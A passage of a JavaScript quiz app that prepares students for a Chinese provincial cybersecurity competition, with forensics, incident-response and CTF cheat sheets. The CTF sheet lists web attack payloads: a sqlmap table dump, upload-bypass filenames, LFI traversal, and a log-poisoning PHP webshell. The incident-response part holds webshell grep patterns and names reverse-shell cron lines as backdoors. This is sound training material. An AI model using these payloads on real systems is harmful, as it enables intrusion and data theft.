利用法。给自己脚本加 SUID 没用，属主还是你自己。","keyPoints":"find / -perm -u=s -type f 2>/dev/null；ls -l 看属主与权限位 s；非常规路径（如 /opt、/usr/local 下自备程序）重点怀疑；GTFOBins 查 SUID 利用写法。","trap":"易错点：系统自带 SUID（如 passwd、sudo、mount）是正常的，别在它们身上耗时间；利用时注意程序可能丢弃特权（setuid 降权），选对参数。","source":"参考题库任务三关卡（职业院校技能大赛中职组，非官方原题答案）"},{"qkey":"tk3-misc-file-structure","task":"task3","level":"杂项 · 文件结构与编码","scoring":"flag 提交 · 3 分","submitFormat":"flag{...}","qtype":"single","scene":"下载附件，文件扩展名与实际文件头不一致，内部数据经过常见编码处理。题面要求识别真实文件类型并逐层还原，找到 flag。","stem":"处理这类杂项附件的正确流程是？","options":["按扩展名双击打开，打不开就放弃","file + xxd 看文件头魔数定真实类型 → binwalk 扫内部结构分离嵌套文件 → 内部数据按编码特征逐层解码，直到 flag 出现","把文件删掉重新下载","只改扩展名就能看到 flag"],"answer":[1],"explanation":"杂项题三板斧：文件头定真身（扩展名是骗局）、binwalk 分离嵌套、编码逐层还原。每还原一层都重新 file 判断新类型，flag 可能藏在最里层文件的字符串里。","keyPoints":"file 附件；xxd 附件 | head 看魔数（PNG 89 50、JPG FF D8、ZIP 50 4B、ELF 7F 45）；binwalk -e 分离；strings 全程 grep flag；编码层认 Base64/Hex/URL 特征。","trap":"易错点：改对扩展名就停手，内部还有编码层；分离出的文件忘记逐个检查；解码顺序反了得到乱码要回退换序。","source":"参考题库任务三关卡（职业院校技能大赛中职组，非官方原题答案）"}],"tikuTasks":[{"id":"task1","title":"任务一 · 网络安全事件响应","scoreNote":"35 分 · 60 分钟 · 7 关（每套抽 7 类）","sceneNote":"A 集团门户 WEB01（CentOS 8 / Nginx 1.20 / PHP 7.4 + MySQL 8.0）首页被篡改植入黑链。素材：access.log、error.log、php-fpm.log、auth.log、ps_aux.txt、wtmp.txt、bash_history、site/ 源码、etc_backup/ 配置备份。分析在 Kali 上做，加固与恢复在堡垒服务器上做。"},{"id":"task2","title":"任务二 · 数字取证调查","scoreNote":"35 分 · 60 分钟 · 7 关（每套抽 7 类）","sceneNote":"A 集团财务服务器 SRV-FIN-01（Ubuntu 22.04 / 内核 5.15）感染恶意程序、非工作时段异常外联。素材：memdump.lime 内存镜像、traffic.pcap、sample.elf、attach.jpg、disk.img、logs/。工具：Volatility、Wireshark、strings、readelf、binwalk、Stegsolve、sleuthkit（fls/icat/mactime）。"},{"id":"task3","title":"任务三 · CTF 实战","scoreNote":"30 分 · 60 分钟 · 每套 6 关","sceneNote":"靶场主机 Linux（CentOS 8），Web 应用 PHP + MySQL。每题 IP 与端口不同，逐题确认；flag 格式 flag{...}，区分大小写，不接受多余空格。只许攻击分配给本赛位的目标。试卷标注每道关卡固定 3 分，与任务总分 30 分的换算以平台判分为准。"}],"tikuNote":"参考题库：2026—2027 年度安徽省职业院校技能大赛网络安全赛项（中职组）竞赛规程与题库（ahjnds.uta.edu.cn 公开附件，10 套 100 页去重拆解）。这是职业院校技能大赛，不是你参加的第十一届安徽省职业技能大赛，关卡练法可借鉴，分值与规则以你比赛的正式技术文件为准。","checklistGroups":[{"id":"infra","title":"模块一 · 企业基础设施安全","weightNote":"参考权重 35 分（新疆 2024）· 待安徽正式文件核实","sourceLabel":"来源：新疆 2024 模块 A + 全国职业院校真题网络与加固阶段","items":[{"key":"infra-fw","title":"防火墙策略配置","practice":"练访问控制策略、NAT/端口映射、安全域划分，按题面只放行指定服务、封禁指定网段，改完保存并验证生效顺序。","selfTest":"自测：从另一网段主机分别访问放行/封禁的端口，能通的通、该拦的拦，且策略顺序调换后能说清为什么结果会变。"},{"key":"infra-switch","title":"三层交换机 / VLAN / IP 配置","practice":"练 VLAN 划分、Access/Trunk 口、VLANIF 网关、静态路由与 DHCP，按拓扑图把 IP 规划逐台配对。","selfTest":"自测：不同 VLAN 主机先不通、配完网关与路由后互 ping 通；用 display 命令核对 VLAN、接口、路由表与题面一致。"},{"key":"infra-win","title":"Windows 服务与账户加固","practice":"练本地安全策略：密码复杂性与长度、账户锁定、禁用 Guest/无用账户、关高危服务、开审核策略与防火墙入站规则。","selfTest":"自测：新建弱口令账户应被策略拒绝；连续输错密码能触发锁定；导出 secpol 配置逐项对题面打勾。"},{"key":"infra-linux","title":"Linux 服务与权限加固","practice":"练 SSH 禁 root/改密钥登录、sudo 最小授权、文件权限与属主、关无用服务、口令策略（PAM/login.defs）。","selfTest":"自测：root 远程密码登录被拒、普通号 sudo 只能跑授权命令；用 ss -tlnp 确认只剩题面要求的端口在监听。"},{"key":"infra-mail-ftp","title":"邮件 / FTP 服务器加固","practice":"练关匿名登录、限制用户目录（chroot）、强口令与登录失败限制、关明文传输或按题面启 TLS、日志开启。","selfTest":"自测：匿名 FTP 登录失败、指定用户只能看自己目录、越级访问上级目录被拒；邮件服务按题面能收发且中继关闭。"},{"key":"infra-app-ops","title":"应用 / 运维服务器加固","practice":"练 Web/数据库/运维服务器的补丁、最小端口、备份与恢复、日志轮转、远程管理白名单，按加固清单逐项落地。","selfTest":"自测：端口扫描只剩业务端口；停掉一个服务后按自己的备份/文档能在 10 分钟内恢复并验证页面可用。"}]},{"id":"ir","title":"模块二 · 事件响应、数字取证与应用安全","weightNote":"参考权重 50 分（太原 2025 模块 A）/ 35 分（新疆 2024）· 待安徽正式文件核实","sourceLabel":"来源：太原 2025 模块 A + 新疆 2024 模块 B + 全国职业院校真题应急与取证阶段","items":[{"key":"ir-centos","title":"CentOS 服务器应急响应全流程","practice":"练 Web 被上传恶意文件的标准处置：查日志定位攻击 IP 与入口、查进程/连接/启动项、揪 WebShell 与异常账户、修复漏洞再验证。","selfTest":"自测：给自己留一个测试 WebShell，能在 20 分钟内写出攻击来源、入侵时间、恶意文件路径、持久化方式四项结论并清除干净。"},{"key":"ir-log","title":"日志溯源与攻击链还原","practice":"练 Web 访问日志、系统 secure/auth.log、Windows 事件（4624/4625/4720）交叉比对，按时间线还原扫描→利用→登录→持久化。","selfTest":"自测：拿一段混合日志，能标出首次扫描、成功利用、异常登录三个时间点，且每个结论都能指到具体日志行。"},{"key":"ir-mem","title":"Windows 内存取证","practice":"练 Volatility：识别镜像 profile、pslist 查异常进程、netscan 查外联、导出可疑进程内存与文件。","selfTest":"自测：对一个练习镜像，能独立列出异常进程名/PID、它的外联 IP:端口，并把可疑文件 dump 出来算哈希。"},{"key":"ir-pcap","title":"通信数据分析取证","practice":"练 Wireshark 过滤：按 IP/协议/关键字筛流、追踪 TCP/HTTP 流、提取传输文件、找明文口令与异常 DNS。","selfTest":"自测：给一个 pcap，能在 15 分钟内答出攻击 IP、被访问的敏感路径、被外传的文件名，并导出该文件。"},{"key":"ir-image","title":"镜像文件取证与删除恢复","practice":"练写保护做镜像、SHA-256 校验、文件雕刻恢复删除文件、查隐藏/伪装文件与时间戳异常。","selfTest":"自测：对练习镜像先算哈希再分析，能恢复一个已删除文件并说明它在未分配空间的位置，分析前后哈希一致。"},{"key":"ir-audit","title":"应用安全与代码审计入门","practice":"练看 Web 源码找注入/上传/包含/越权点，逆向题的入口函数定位，知道审计结论要落到具体文件与行号。","selfTest":"自测：给一段带漏洞的示例代码，能指出漏洞类型、触发参数、利用条件和修复写法四要素，不靠猜。"}]},{"id":"ctf","title":"模块三 · CTF 夺旗","weightNote":"参考权重 50 分（太原 2025 模块 B）/ 30 分（新疆 2024）· 待安徽正式文件核实","sourceLabel":"来源：太原 2025 模块 B 题型拆解","items":[{"key":"ctf-enum","title":"信息收集与枚举","practice":"练端口/服务枚举、目录与子域枚举、指纹识别，先枚举全再动手，不跳步直接爆破。","selfTest":"自测：对一个练习靶机，10 分钟内交出开放端口、服务版本、可疑路径清单，漏掉关键入口算不过关。"},{"key":"ctf-db","title":"数据库攻击","practice":"练 SQL 注入联合/报错/盲注的基本链路、弱口令与未授权访问的识别，拿到数据后按 Flag 格式定位目标字段。","selfTest":"自测：在练习注入点上能独立完成判列数→查库名→查表→取目标数据全流程，并写清每一步用的判断依据。"},{"key":"ctf-app","title":"应用攻击（Web 为主）","practice":"练文件上传、文件包含、命令执行、反序列化等常见 Web 题型的识别与利用链，准备好常用绕过思路。","selfTest":"自测：随机抽一道基础 Web 练习题，40 分钟内拿到 Flag；超时就记录卡在哪一步，针对性补那一步。"},{"key":"ctf-os-privesc","title":"操作系统攻击与提权","practice":"练拿到低权限 shell 后的提权枚举：系统版本与补丁、SUID/计划任务/服务配置错误、凭据文件搜索。","selfTest":"自测：在练习靶机上从普通用户提到管理员/root，并能复述提权点是什么、为什么能提，不是背命令碰运气。"},{"key":"ctf-reverse","title":"逆向分析","practice":"练静态看字符串与关键函数、动态调试跟校验逻辑，常见题型是找 Flag 校验算法再反推输入。","selfTest":"自测：给一个练习小程序，能定位校验函数、说清校验规则，并算出正确输入拿到 Flag。"},{"key":"ctf-crypto-stego","title":"密码与隐写","practice":"练常见编码与古典密码识别、哈希类型判断，隐写的 LSB、文件头、压缩包伪加密与附加数据检查。","selfTest":"自测：混合给 3 个小题（编码、哈希、图片隐写各一），能先判类型再选工具，全部解出才算过关。"}]}],"checklistSources":[{"label":"太原 2025 技术文件（依据第 47 届世赛）","detail":"模块 A 事件响应/数字取证/应用安全 50 分，模块 B CTF 夺旗 50 分","url":"https://rsj.taiyuan.gov.cn/u/cms/site53/202509/09105946iddz.pdf"},{"label":"新疆 2024 技术文件（依据第 46 届世赛 / 第二届全国技能大赛）","detail":"企业基础设施安全 35 分、事件响应/取证/应用安全 35 分、CTF 30 分","url":"https://rst.xinjiang.gov.cn/xjrst/tzgg/202409/68de9e041738493bb7d9e95ca11eb100/files/10.自治区第二届职业技能大赛网络安全项目技术工作文件-20240913124457633005.pdf"},{"label":"全国职业院校技能大赛 · 信息安全管理与评估真题结构","detail":"防火墙/三层交换机、CentOS 应急响应、Windows 内存取证、流量与镜像取证、各类服务器加固","url":"https://gm7.org/archives/54415"}],"tools":[{"id":"task1","title":"任务一 · 事件响应","subtitle":"日志定位攻击源 → 进程/端口排查 → 清后门 → 查 WebShell → 账号审计","items":[{"name":"grep / awk / sort 统计攻击 IP","use":"从 Nginx/Apache 访问日志里统计谁打得最凶、首次异常时间。access.log 换成题目给的日志路径。","commands":["awk '{print $1}' access.log | sort | uniq -c | sort -nr | head -20","grep \"攻击IP\" access.log | head -5","awk '$9 ~ /^4|^5/ {print $1, $9, $7}' access.log | sort | uniq -c | sort -nr | head"],"tip":"第一列 IP、$9 状态码、$7 请求路径；先看请求量异常的 IP，再看它最早一条请求的时间，就是首次异常时间。"},{"name":"日志检索：SQL 注入 / 文件上传","use":"在日志里定位注入点、注入类型和上传木马的请求。","commands":["grep -iE \"union|select|sleep|benchmark|information_schema\" access.log","grep -iE \"\\.php|upload|\\.phtml|\\.jsp\" access.log","grep -iE \"union.*select|or 1=1|and 1=1\" access.log | head -20"],"tip":"带 union select 是联合注入，sleep/benchmark 是时间盲注；上传成功通常看 POST 到上传接口后紧跟访问 .php 文件。"},{"name":"ps auxf 看进程树","use":"找异常进程：名字伪装、父进程不对、跑在临时目录下的进程。","commands":["ps auxf","ps aux --sort=-%cpu | head -15","ls -l /proc/\u003cPID>/exe"],"tip":"/proc/\u003cPID>/exe 指向已删除文件（deleted）或 /tmp、/dev/shm 下的程序，基本就是木马进程。"},{"name":"ss -tunlp 看监听端口","use":"查可疑监听端口和外联连接，定位后门端口/C2。","commands":["ss -tunlp","ss -tunap | grep ESTAB","netstat -tunlp"],"tip":"陌生高位端口 + 陌生进程名 = 重点怀疑；外联到陌生公网 IP 的连接记下来写进报告。"},{"name":"lsof -p 看进程打开的文件","use":"确认某个可疑进程在读什么文件、连什么地址、日志写到哪。","commands":["lsof -p \u003cPID>","lsof -i :\u003c端口>","lsof -u \u003c用户名>"]},{"name":"后门清除：crontab / cron.d / rc.local","use":"清除定时任务和开机启动后门，删之前先截图/记录内容再删。","commands":["cat /etc/crontab; ls -la /etc/cron.d/ /var/spool/cron/crontabs/","crontab -l; crontab -l -u \u003c用户名>","cat /etc/rc.local"],"tip":"每分钟 curl/wget 陌生地址、bash -i 反弹 shell 的定时任务就是后门；删掉对应行，别把正常业务任务一起清了。"},{"name":"后门清除：systemd 服务","use":"排查伪装成系统服务的持久化后门。","commands":["systemctl list-unit-files --state=enabled","systemctl cat \u003c可疑服务名>","systemctl disable --now \u003c可疑服务名> && systemctl daemon-reload"],"tip":"ExecStart 指向 /tmp、隐藏目录或下载脚本的服务就是后门；禁用后记得 daemon-reload，平台 check 才认。"},{"name":"后门清除：authorized_keys","use":"清除攻击者留下的 SSH 公钥后门，防止免密登录。","commands":["cat /root/.ssh/authorized_keys","find /home -name authorized_keys -exec ls -l {} \\; -exec cat {} \\;","grep -iE \"PermitRootLogin|PasswordAuthentication\" /etc/ssh/sshd_config"],"tip":"不认识的公钥整行删掉；顺手确认 sshd_config 没被改成允许 root 密码登录。"},{"name":"WebShell 排查：find + grep 危险函数","use":"在网站目录里找一句话木马和隐藏 WebShell。","commands":["find /var/www -name \"*.php\" -newer /var/www/index.php -ls","grep -rnE \"eval|assert|base64_decode|system\\(|shell_exec|passthru\" /var/www --include=\"*.php\"","find /var/www -name \"*.php\" -mtime -7 -ls"],"tip":"先用 -newer/-mtime 缩小到入侵时间窗内改过的文件，再 grep 危险函数；图片目录里出现 .php 几乎必是木马。"},{"name":"账号审计：/etc/passwd 查 UID 0","use":"找攻击者加的隐藏超级用户和异常账号。","commands":["awk -F: '$3==0 {print $1, $3, $6, $7}' /etc/passwd","cat /etc/passwd | grep -E \"/bin/bash|/bin/sh\"","ls -la /home/"],"tip":"除 root 外还有 UID 0 的账号就是后门账号；能登录 shell 的账号逐个核对是不是业务需要。"},{"name":"账号审计：last / lastb / auth.log","use":"还原谁在什么时候从哪登录成功、爆破了多少次。","commands":["last -20; lastb -20","grep \"Accepted\" /var/log/auth.log","grep \"Failed password\" /var/log/auth.log | awk '{print $(NF-3)}' | sort | uniq -c | sort -nr | head"],"tip":"CentOS 上日志是 /var/log/secure；Accepted 的来源 IP 和时间要和 Web 日志的攻击 IP 对上，时间线才完整。"}]},{"id":"task2","title":"任务二 · 数字取证","subtitle":"内存 Volatility → 流量 Wireshark/tshark → 样本 → 隐写 → 磁盘镜像","items":[{"name":"Volatility：先认系统 imageinfo","use":"内存镜像第一步：确认系统版本/profile，后面所有插件都靠它。","commands":["vol.py -f memdump.lime imageinfo","vol.py -f memdump.lime --profile=\u003cProfile> pslist"],"tip":"imageinfo 给出的 Suggested Profile 记下来，后面每条命令都要带 --profile；取证顺序：先内存、后磁盘，别先关机。"},{"name":"Volatility：pslist / pstree 找恶意进程","use":"列进程和进程树，找父子关系异常、名字伪装的进程。","commands":["vol.py -f memdump.lime --profile=\u003cProfile> pslist","vol.py -f memdump.lime --profile=\u003cProfile> pstree","vol.py -f memdump.lime --profile=\u003cProfile> psscan"],"tip":"psscan 能扫到被隐藏/已退出的进程，和 pslist 对比，多出来的就是被藏的；svch0st、scvhost 这类拼写伪装盯紧。"},{"name":"Volatility：netscan 看 C2 外联","use":"看内存里残留的网络连接，定位 C2 地址和端口。","commands":["vol.py -f memdump.lime --profile=\u003cProfile> netscan","vol.py -f memdump.lime --profile=\u003cProfile> connections"],"tip":"把外联 IP/端口和对应 PID 记下来，再和 pslist 对上是哪个进程在外联，报告里成对写。"},{"name":"Volatility：cmdline / bash 还原命令","use":"还原攻击者在机器上执行过的命令历史。","commands":["vol.py -f memdump.lime --profile=\u003cProfile> cmdline","vol.py -f memdump.lime --profile=\u003cProfile> bash","vol.py -f memdump.lime --profile=\u003cProfile> consoles"],"tip":"Linux 镜像用 bash 插件，Windows 看 cmdline/consoles；下载地址、落盘路径常直接藏在命令里。"},{"name":"Volatility：dumpfiles 提取文件","use":"把内存里的恶意文件/文档提取出来算哈希、看内容。","commands":["vol.py -f memdump.lime --profile=\u003cProfile> filescan | grep -iE \"\\.exe|\\.dll|\\.txt\"","vol.py -f memdump.lime --profile=\u003cProfile> dumpfiles -Q \u003c偏移地址> -D ./out"],"tip":"先 filescan 拿到偏移地址再 dumpfiles；提取完立刻 md5sum/sha256sum，哈希常是提交项。"},{"name":"Wireshark 过滤器","use":"流量包里定位 HTTP 请求、攻击流和外联会话。","commands":["http.request","tcp.stream eq 0","ip.addr == \u003c攻击IP>","http.request.method == \"POST\""],"tip":"右键 Follow → TCP Stream 看完整会话；导出文件用 File → Export Objects → HTTP，把上传的木马/下载的样本导出来。"},{"name":"tshark 命令行分析流量","use":"没图形界面或要批量统计时，用 tshark 读 pcap。","commands":["tshark -r traffic.pcap -Y http","tshark -r traffic.pcap -q -z conv,ip","tshark -r traffic.pcap -Y \"http.request\" -T fields -e ip.src -e http.host -e http.request.uri"],"tip":"conv,ip 先看谁和谁通信量最大，锁定攻击 IP 后再 -Y 过滤细看。"},{"name":"样本初筛：file / strings / readelf","use":"拿到 ELF/可疑文件先不运行，静态看它是什么、藏了什么字符串。","commands":["file sample.elf","strings sample.elf | grep -iE \"http|/bin|flag|passwd\"","readelf -h sample.elf"],"tip":"strings 里常直接出 C2 地址、flag 或硬编码密码；file 说是脚本就直接 cat 看源码。"},{"name":"哈希指纹：md5sum / sha256sum","use":"给样本、提取文件、镜像算指纹，提交和报告都要用。","commands":["md5sum sample.elf","sha256sum sample.elf","sha256sum disk.img"],"tip":"题目让交哪个就交哪个，别把 md5 和 sha256 交反；复制时注意别带空格和文件名。"},{"name":"隐写：binwalk 查藏文件","use":"看图片/附件里有没有藏压缩包、脚本等第二层文件。","commands":["binwalk attach.jpg","binwalk -e attach.jpg","foremost -i attach.jpg -o out/"],"tip":"binwalk 扫出 Zip/RAR 偏移就是藏了文件，-e 提取；提取出的压缩包可能还要密码，看题目其他线索。"},{"name":"隐写：exiftool / strings / Stegsolve","use":"看图片元数据、尾部附加文本和 LSB 像素隐写。","commands":["exiftool attach.jpg","strings attach.jpg | tail -20","xxd attach.jpg | tail -5"],"tip":"exiftool 的 Comment/Description 常藏提示；Stegsolve 打开图片逐个通道看 LSB，出现二维码/文字就存下来。"},{"name":"磁盘取证 Sleuth Kit：fls / icat / mactime","use":"不挂载直接列镜像文件、提取已删除文件、做时间线。","commands":["fls -r disk.img","fls -r -d disk.img","icat disk.img \u003cinode> > recovered.txt","mactime -b bodyfile.txt"],"tip":"fls -d 只看已删除文件，inode 号拿去 icat 提取；提取后先 file 确认类型再打开。"}]},{"id":"task3","title":"任务三 · CTF 实战","subtitle":"信息收集 → 注入/上传/包含 → 提权 → 编码杂项，每关 3 分先拿软柿子","items":[{"name":"nmap -sV 扫端口和服务","use":"开局先摸清目标开了什么端口、跑的什么服务版本。","commands":["nmap -sV \u003c目标IP>","nmap -sV -p- \u003c目标IP>","nmap -sC -sV \u003c目标IP>"],"tip":"默认只扫常用端口，找不到入口再 -p- 全端口；服务版本号记下来，可能直接对应已知漏洞。"},{"name":"dirsearch / gobuster 扫目录","use":"找隐藏目录和敏感文件泄露：.git、.env、backup.zip、后台路径。","commands":["dirsearch -u http://\u003c目标IP>/","gobuster dir -u http://\u003c目标IP>/ -w /usr/share/wordlists/dirb/common.txt","curl -s http://\u003c目标IP>/.env; curl -s http://\u003c目标IP>/robots.txt"],"tip":"扫到 .git 就想办法还原源码，.env 里常有数据库密码和 flag 线索，backup.zip 直接下载解压看。"},{"name":"SQL 注入判断与 sqlmap","use":"先手工判断注入类型（联合/报错/布尔/时间盲注），再上 sqlmap 省时间。","commands":["sqlmap -u \"http://\u003c目标IP>/index.php?id=1\" --batch --dbs","sqlmap -u \"http://\u003c目标IP>/index.php?id=1\" -D \u003c库名> --tables","sqlmap -u \"http://\u003c目标IP>/index.php?id=1\" -D \u003c库名> -T \u003c表名> --dump"],"tip":"手工先试 id=1' 看报错、id=1 and 1=1 / 1=2 看回显差异；POST 注入用 --data 或 -r 保存的请求包。"},{"name":"文件上传绕过","use":"上传点只拦表面时，改扩展名、MIME、双写绕过过滤。","commands":["shell.php5 / shell.phtml / shell.php.123","Content-Type: image/jpeg（抓包改 MIME）","shell.pphphp（双写，过滤删一次 php 后剩 shell.php）"],"tip":"先传正常图片确认上传路径和回显，再逐个试绕过；传上去后访问文件确认能执行再找 flag。"},{"name":"文件包含 + 日志投毒","use":"包含参数能读文件时，先读源码/配置；能包含日志就投毒拿 shell。","commands":["?file=../../../../etc/passwd","?file=php://filter/convert.base64-encode/resource=index.php","User-Agent: \u003c?php system($_GET['cmd']); ?> 然后包含 access.log"],"tip":"php://filter 读源码不执行，base64 解码看过滤逻辑；日志投毒先发一请求把代码写进日志，再包含日志文件。"},{"name":"提权：sudo -l","use":"拿到低权限 shell 后第一件事：看能以 root 身份跑什么命令。","commands":["sudo -l","id; whoami; uname -a"],"tip":"sudo 能跑 vim/less/find/awk 这类能逃逸的程序基本等于 root；先 id 确认当前身份再想提权路径。"},{"name":"提权：find 找 SUID","use":"找带 SUID 位的程序，借它以文件属主（常是 root）权限执行。","commands":["find / -perm -4000 -type f 2>/dev/null","ls -la /usr/bin/\u003c可疑程序>","find / -writable -type f 2>/dev/null | grep -v proc | head"],"tip":"和系统自带 SUID 对比，多出来的自定义程序就是提权点；顺手看可写脚本/crontab 有没有 root 在跑的。"},{"name":"编码杂项：base64 / CyberChef / xxd","use":"多层编码、文件头被改的杂项题，先认编码再逐层解。","commands":["echo \"\u003c字符串>\" | base64 -d","xxd file | head -5","file file; strings file | head -20"],"tip":"CyberChef 拖 Magic 自动识别多层编码；xxd 看文件头魔数对不对（PNG 是 89 50 4E 47，ZIP 是 50 4B），不对就改回来。"}]}]};
+var LETTERS = ["A","B","C","D","E","F"];
+var STORE_KEY = "netsec-quiz-static-v1";
+
+/* ---------- local progress (this browser only) ---------- */
+function emptyStore(){
+  return { v:1, bank:{attempts:{},bookmarks:[]}, scenario:{attempts:{},lastRun:null},
+           tiku:{attempts:{}}, checklist:[] };
+}
+var store = emptyStore();
+var storeOK = true;
+try{
+  var raw = localStorage.getItem(STORE_KEY);
+  if(raw){
+    var parsed = JSON.parse(raw);
+    if(parsed && parsed.v === 1 && parsed.bank && parsed.scenario && parsed.tiku) store = parsed;
+  }
+}catch(e){ storeOK = false; }
+function save(){
+  try{ localStorage.setItem(STORE_KEY, JSON.stringify(store)); }
+  catch(e){ if(storeOK){ storeOK = false; notice = "这台设备的浏览器不让存进度（可能是无痕模式），刷题照常，但关掉页面进度会丢。"; render(); } }
+}
+function recordAttempt(bucket, qkey, correct){
+  var a = store[bucket].attempts[qkey] || {n:0, ok:0, last:null};
+  a.n += 1; if(correct) a.ok += 1; a.last = correct;
+  store[bucket].attempts[qkey] = a; save();
+}
+function bucketStats(bucket){
+  var total = 0, correct = 0, wrongKeys = [], masteredKeys = [];
+  var attempts = store[bucket].attempts;
+  Object.keys(attempts).forEach(function(k){
+    total += attempts[k].n; correct += attempts[k].ok;
+    if(attempts[k].last) masteredKeys.push(k); else wrongKeys.push(k);
+  });
+  return { total:total, correct:correct, wrongKeys:wrongKeys, masteredKeys:masteredKeys };
+}
+
+/* ---------- helpers ---------- */
+function esc(s){
+  return String(s == null ? "" : s).replace(/&/g,"&amp;").replace(/</g,"&lt;")
+    .replace(/>/g,"&gt;").replace(/"/g,"&quot;");
+}
+function shuffle(arr){
+  var a = arr.slice();
+  for(var i = a.length - 1; i > 0; i--){
+    var j = Math.floor(Math.random() * (i + 1));
+    var t = a[i]; a[i] = a[j]; a[j] = t;
+  }
+  return a;
+}
+function sameSet(a, b){
+  if(a.length !== b.length) return false;
+  var sa = a.slice().sort(function(x,y){return x-y;});
+  var sb = b.slice().sort(function(x,y){return x-y;});
+  return sa.every(function(v,i){ return v === sb[i]; });
+}
+function byKey(list){
+  var m = {}; list.forEach(function(q){ m[q.qkey] = q; }); return m;
+}
+var bankByKey = byKey(DATA.bank), scByKey = byKey(DATA.scenarios), tkByKey = byKey(DATA.tiku);
+function qtypeLabel(t){ return t === "multi" ? "多选题" : t === "judge" ? "判断题" : "单选题"; }
+function answerText(q){
+  return q.answer.map(function(i){ return LETTERS[i] + ". " + q.options[i]; }).join("；");
+}
+function progressBar(pct, label){
+  return '<div class="bar mt3" role="progressbar" aria-valuenow="' + pct + '" aria-valuemin="0" aria-valuemax="100" aria-label="' + esc(label) + '"><i style="width:' + pct + '%"></i></div>';
+}
+
+/* ---------- view state ---------- */
+var view = { kind:"home" };
+var session = null;
+var notice = "";
+var confirmReset = false;
+var toolQuery = "";
+var toolOpen = { task1:true, task2:true, task3:true };
+var copiedCmd = "";
+
+function go(v){ view = v; notice = ""; window.scrollTo(0,0); render(); }
+
+function startSession(kind, title, keys, taskId){
+  if(!keys.length) return;
+  session = { kind:kind, title:title, keys:keys, taskId:taskId || null, idx:0,
+              selected:[], revealed:false, lastCorrect:null, right:0, wrong:0, wrongKeys:[] };
+  go({ kind:"quiz" });
+}
+function startRandom(){
+  var mastered = bucketStats("bank").masteredKeys;
+  var fresh = DATA.bank.filter(function(q){ return mastered.indexOf(q.qkey) < 0; });
+  var rest = DATA.bank.filter(function(q){ return mastered.indexOf(q.qkey) >= 0; });
+  var pool = shuffle(fresh).concat(shuffle(rest)).slice(0, 10);
+  startSession("bank", "随机刷题", pool.map(function(q){ return q.qkey; }));
+}
+function startTiku(taskId, keys){
+  var task = DATA.tikuTasks.filter(function(t){ return t.id === taskId; })[0];
+  var pool = keys || DATA.tiku.filter(function(q){ return q.task === taskId; }).map(function(q){ return q.qkey; });
+  if(task) startSession("tiku", task.title, pool, taskId);
+}
+function currentQuestion(){
+  if(!session) return null;
+  var key = session.keys[session.idx];
+  if(session.kind === "bank") return bankByKey[key];
+  if(session.kind === "scenario") return scByKey[key];
+  return tkByKey[key];
+}
+function choose(idx){
+  var q = currentQuestion();
+  if(!q || session.revealed) return;
+  if(q.qtype === "multi"){
+    var i = session.selected.indexOf(idx);
+    if(i >= 0) session.selected.splice(i,1); else session.selected.push(idx);
+    render(); return;
+  }
+  reveal([idx]);
+}
+function reveal(selected){
+  var q = currentQuestion();
+  if(!q) return;
+  var correct = sameSet(selected, q.answer);
+  recordAttempt(session.kind, q.qkey, correct);
+  session.selected = selected; session.revealed = true; session.lastCorrect = correct;
+  if(correct) session.right += 1;
+  else { session.wrong += 1; session.wrongKeys.push(q.qkey); }
+  render();
+}
+function nextQuestion(){
+  if(session.idx + 1 >= session.keys.length){
+    if(session.kind === "scenario" && session.keys.length === DATA.scenarios.length){
+      store.scenario.lastRun = { total:session.keys.length, correct:session.right, finishedAt:Date.now() };
+      save();
+    }
+    go({ kind:"summary" });
+  }else{
+    session.idx += 1; session.selected = []; session.revealed = false; session.lastCorrect = null;
+    window.scrollTo(0,0); render();
+  }
+}
+
+/* ---------- home ---------- */
+function homeHtml(){
+  var stats = bucketStats("bank");
+  var accuracy = stats.total ? Math.round(stats.correct / stats.total * 100) + "%" : "—";
+  var tkStats = bucketStats("tiku");
+  var checklistTotal = DATA.checklistGroups.reduce(function(n,g){ return n + g.items.length; }, 0);
+  var lastRun = store.scenario.lastRun;
+  var h = "";
+  h += '<h1 class="kicker">第十一届安徽省职业技能大赛 · 世赛选拔《网络安全》备赛刷题</h1>';
+  h += '<p class="note mt3" role="note">静态版：进度只存在<b>这台手机的浏览器</b>里，你和队友各存各的、<b>不互相同步</b>。关掉重开不丢；清浏览器缓存或换浏览器会丢，重要进度可以先在页尾导出备份。</p>';
+  h += '<div class="stats">'
+     + '<div class="stat"><b>' + stats.total + '</b><span>已答题次</span></div>'
+     + '<div class="stat"><b>' + accuracy + '</b><span>总正确率</span></div>'
+     + '<button type="button" class="stat" data-act="wrong" aria-label="打开错题本"><b class="danger">' + stats.wrongKeys.length + '</b><span>错题待重练 →</span></button>'
+     + '</div>';
+  h += '<button type="button" class="btn btn-primary term mt4" style="font-size:1.25rem" data-act="random">继续刷题 · 随机 10 道</button>';
+  h += '<div class="grid2">'
+     + '<button type="button" class="btn btn-plain" data-act="wrong">错题本（' + stats.wrongKeys.length + '）</button>'
+     + '<button type="button" class="btn btn-plain" data-act="bookmarks">我的收藏（' + store.bank.bookmarks.length + '）</button>'
+     + '</div>';
+
+  h += '<h2 class="sec">参考题库 · 按任务一二三练</h2>';
+  h += '<p class="note mt2" role="note">⚠ 参考题库：2026—2027 年度安徽省职业院校技能大赛网络安全赛项（中职组）规程与题库（ahjnds.uta.edu.cn 公开附件，10 套 100 页去重拆解）。这是职业院校技能大赛，<strong>不是第十一届安徽省职业技能大赛的官方题</strong>，关卡练法可借鉴，分值与规则以正式技术文件为准。学生实操 180 分钟：任务一 35 分、任务二 35 分、任务三 30 分，各 60 分钟。</p>';
+  h += '<div class="stack mt3">';
+  DATA.tikuTasks.forEach(function(task){
+    var qs = DATA.tiku.filter(function(q){ return q.task === task.id; });
+    var mastered = qs.filter(function(q){ return tkStats.masteredKeys.indexOf(q.qkey) >= 0; }).length;
+    var wrongKeys = qs.filter(function(q){ return tkStats.wrongKeys.indexOf(q.qkey) >= 0; }).map(function(q){ return q.qkey; });
+    var pct = qs.length ? Math.round(mastered / qs.length * 100) : 0;
+    h += '<div class="card"><div class="row-between"><h3 style="margin:0;font-size:1rem">' + esc(task.title) + '</h3>'
+       + '<span class="term sm dim">已掌握 ' + mastered + '/' + qs.length + '</span></div>'
+       + '<p class="term xs accent mt1" style="margin-bottom:0">' + esc(task.scoreNote) + '</p>'
+       + '<p class="sm dim lh mt2" style="margin-bottom:0">' + esc(task.sceneNote) + '</p>'
+       + progressBar(pct, task.title + " 掌握进度")
+       + '<button type="button" class="btn btn-primary mt3" data-act="tiku" data-task="' + task.id + '">练' + esc(task.title.split(" · ")[0]) + '（' + qs.length + ' 关）</button>';
+    if(wrongKeys.length){
